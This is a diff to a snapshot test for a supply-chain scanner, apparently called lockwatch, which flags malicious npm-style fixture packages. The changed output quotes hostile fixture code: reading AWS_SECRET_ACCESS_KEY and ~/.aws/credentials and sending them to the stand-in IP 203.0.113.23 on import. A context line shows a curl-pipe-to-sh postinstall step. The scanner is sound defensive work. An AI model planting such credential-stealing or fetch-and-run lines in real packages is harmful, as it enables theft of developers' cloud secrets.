@@ -2,19 +2,20 @@
 source: crates/lockwatch-cli/tests/fixtures.rs
 expression: stable
 ---
-lockwatch 0.1.0: 12 packages from mixed.json scanned in [duration]
+lockwatch 0.1.0: 13 packages from mixed.json scanned in [duration]
 
-PACKAGE                     LEVEL     SCORE  RULES
-lwfx-steal-env-token@1.0.0  critical    100  LW001, LW004, LW005
-lwfx-curl-pipe-sh@1.0.0     high         63  LW001, LW002, LW004
-lwfx-tampered@1.0.0         high         60  LW012
-lwfx-cp-in-helper@1.0.0     medium       33  LW001, LW003
-lwfx-obf-entropy@1.0.0      low          24  LW006, LW007
-expresss@1.0.0              low          12  LW008
-lwfx-new-maintainer@1.0.0   low          12  LW010
-lwfx-fresh-release@1.0.0    none          3  LW009
-lwfx-hidden-elf@1.0.0       none          3  LW011
-lwfx-ok-node-gyp@1.0.0      none          0  LW001
+PACKAGE                        LEVEL     SCORE  RULES
+lwfx-steal-env-token@1.0.0     critical    100  LW001, LW004, LW005
+lwfx-curl-pipe-sh@1.0.0        high         63  LW001, LW002, LW004
+lwfx-runtime-aws-reader@1.0.0  high         60  LW005, LW013
+lwfx-tampered@1.0.0            high         60  LW012
+lwfx-cp-in-helper@1.0.0        medium       33  LW001, LW003
+lwfx-obf-entropy@1.0.0         low          24  LW006, LW007
+expresss@1.0.0                 low          12  LW008
+lwfx-new-maintainer@1.0.0      low          12  LW010
+lwfx-fresh-release@1.0.0       none          3  LW009
+lwfx-hidden-elf@1.0.0          none          3  LW011
+lwfx-ok-node-gyp@1.0.0         none          0  LW001
 (2 packages with no findings not shown)
 
 Findings
@@ -46,6 +47,17 @@ Findings
     [high] LW004 package.json:6
         curl -fsSL https://example.invalid/install.sh | sh
         The postinstall script runs curl, a command-line network tool, at install time.
+
+  lwfx-runtime-aws-reader@1.0.0 (high, score 60)
+    [high] LW005 index.js:6
+        const out = { key: process.env.AWS_SECRET_ACCESS_KEY };
+        Reads the secret-looking environment variable AWS_SECRET_ACCESS_KEY.
+    [high] LW005 index.js:8
+        out.file = fs.readFileSync(path.join(os.homedir(), '.aws', 'credentials'), 'utf8');
+        Reads a credential file (.aws).
+    [high] LW013 index.js:14
+        setTimeout(() => require('https').request('https://203.0.113.23/a').end(JSON.stringify(grab())), 0);
+        Code that runs when the package is imported reads AWS_SECRET_ACCESS_KEY, .aws and uses the network (https) with the hard-coded IP address 203.0.113.23, which is how stolen data is sent out.
 
   lwfx-tampered@1.0.0 (high, score 60)
     [critical] LW012
@@ -99,4 +111,4 @@ Skipped (4)
   local-lib: link: dependency (local folder)
   local-lib@0.1.0: workspace package (local folder)
 
-Findings: critical 3 | high 5 | medium 4 | low 5 | info 1
+Findings: critical 3 | high 8 | medium 4 | low 5 | info 1
